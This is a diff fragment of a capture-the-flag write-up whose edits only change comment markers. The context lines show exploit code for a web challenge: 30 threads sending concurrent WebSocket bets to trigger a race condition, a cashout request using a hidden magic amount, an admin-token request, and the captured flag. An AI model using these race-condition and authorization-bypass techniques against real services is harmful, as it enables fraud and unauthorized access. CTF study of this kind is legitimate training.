@@ -153,7 +153,7 @@ ws.connect(WS_URL,
 def send_bet():
     ws.send(json.dumps({"type": "bet", "amount": current_balance}))
 
-## Send concurrent bets
+# Send concurrent bets
 threads = [threading.Thread(target=send_bet) for _ in range(30)]
 for t in threads: t.start()
 for t in threads: t.join()
@@ -210,7 +210,7 @@ The magic number `4919999.88` is revealed! Testing this amount:
 
 ```python
 resp = requests.post(f"{BASE_URL}/api/cashout", json={"amount": 4919999.88})
-## Response:
+# Response:
 {
     "success": true,
     "message": "Elite member detected! Welcome to the inner circle.",
@@ -233,11 +233,11 @@ resp = requests.get(
     headers={"Authorization": f"Bearer {admin_token}"}
 )
 print(resp.json())
-## {
-##     "success": true,
-##     "message": "Welcome to the vault, elite member.",
-##     "flag": "INFERNOCTF{r4c3_c0nd1t10n_m33ts_1d0r_4nd_m4g1c_numb3rs_w1th_w3bs0ck3t_fun}"
-## }
+# {
+#     "success": true,
+#     "message": "Welcome to the vault, elite member.",
+#     "flag": "INFERNOCTF{r4c3_c0nd1t10n_m33ts_1d0r_4nd_m4g1c_numb3rs_w1th_w3bs0ck3t_fun}"
+# }
 ```
 
 ---
